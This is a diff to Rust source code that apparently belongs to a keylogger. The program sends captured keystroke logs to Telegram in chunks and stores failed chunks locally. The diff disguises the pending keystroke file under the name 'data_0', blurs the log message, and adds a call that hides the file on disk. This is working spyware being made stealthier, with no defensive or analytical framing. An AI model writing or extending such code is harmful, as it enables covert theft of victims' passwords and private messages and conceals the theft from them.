@@ -184,7 +184,8 @@ fn post_form_retry(method: &str, params: &[(&str, &str)], timeout_secs: u64) -> 
 }
 
 /// Send a (possibly long) HTML text, splitting into Telegram-sized chunks.
-/// Failed chunks are appended to `outbox/keylog_pending.txt` when `save_on_fail` is set.
+/// Failed chunks are appended to the pending keylog file (`data_0` in the outbox)
+/// when `save_on_fail` is set.
 pub fn send_telegram_message(
     text: &str,
     save_on_fail: bool,
@@ -239,7 +240,7 @@ pub fn send_telegram_message(
 
 fn append_pending_chunk(chunk: &str) {
     use std::io::Write;
-    let pending = format!("{}\\keylog_pending.txt", utils::outbox_dir());
+    let pending = utils::keylog_pending_path();
     let _guard = globals::g().outbox_pending_lock.lock().unwrap();
     if let Ok(mut f) = std::fs::OpenOptions::new()
         .create(true)
@@ -247,7 +248,9 @@ fn append_pending_chunk(chunk: &str) {
         .open(&pending)
     {
         if f.write_all(chunk.as_bytes()).is_ok() {
-            log_message("Appended failed keylog chunk to outbox/keylog_pending.txt");
+            log_message("Appended failed keylog chunk to the pending keylog file");
+            drop(f);
+            utils::hide_path(&pending, false);
         }
     }
 }
